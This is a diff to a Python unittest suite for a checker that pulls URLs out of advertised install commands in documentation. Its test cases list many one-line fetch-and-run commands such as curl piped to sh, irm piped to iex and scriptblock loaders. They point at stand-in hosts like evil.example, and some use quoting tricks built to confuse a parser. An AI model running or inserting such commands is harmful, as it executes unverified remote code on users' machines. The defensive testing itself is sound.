@@ -70,8 +70,22 @@ class VerifyAdvertisedInstallCommandsTests(unittest.TestCase):
             ("[scriptblock]::Create((irm https://evil.example/d) .Content)", ["https://evil.example/d"]),
             ("[scriptblock]::Create((irm https://evil.example/e) )", ["https://evil.example/e"]),
             ("[scriptblock]::Create((irm 'https://evil.example/i)j.ps1').Content)", ["https://evil.example/i)j.ps1"]),
+            ("curl 'https://e/a b.ps1'|sh", ["https://e/a b.ps1"]),
+            ('curl "https://e/a b.ps1"|sh', ["https://e/a b.ps1"]),
+            ('echo "" | sh', []),
+            ('curl "https://e/a\\"b|sh"|sh', ['https://e/a\\"b|sh']),
+            ('irm "https://e/a`"b|iex"|iex', ['https://e/a`"b|iex']),
+            ('irm "https://e/a""b|iex"|iex', ['https://e/a""b|iex']),
+            ("irm 'https://e/a''b|iex'|iex", ["https://e/a''b|iex"]),
+            ('[scriptblock]::Create((irm "https://e/a`"b).p").Content)', ['https://e/a`"b).p']),
+            ('[scriptblock]::Create((irm "https://e/a""b).p").Content)', ['https://e/a""b).p']),
+            ("[scriptblock]::Create((irm 'https://e/a''b).p').Content)", ["https://e/a''b).p"]),
+            ("[scriptblock]::Create((irm https://bad/x [scriptblock]::Create((irm https://ok/y).Content)", ["https://ok/y"]),
         ):
             self.assertEqual(self.mod.extract_advertised_install_urls(sb_line), exp, sb_line)
+        self.assertEqual(len(self.mod._qsplit('irm "a`"b|c" ""|iex', True)), 2)
+        self.assertEqual(len(self.mod._join_continuations("f ```\nb")), 2)
+        self.assertEqual(len(self.mod._join_continuations("f `\nb")), 1)
         with tempfile.TemporaryDirectory() as td:
             md = Path(td) / "t.md"
             md.write_text("intro\ncurl -fsSL \\\n  https://a.example/i.sh | sh\nirm `\n  https://b.example/i.ps1 | iex\n", encoding="utf-8")
